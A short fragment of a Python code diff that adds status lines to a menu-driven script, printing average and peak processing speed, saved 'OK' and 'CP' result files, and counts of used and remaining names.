+          f"| Avg: {avg_speed:.1f}/s | Peak: {peak_speed:.1f}/s")
+    print(f"    OK saved -> {OK_FILE.name} | CP saved -> {CP_FILE.name}")
+    print(f"    Session used -> {USED_FILE.name}: {used_now:,} | Names left: {state['remaining']:,}")
     input("\nPress Enter to return to menu...")
 
 
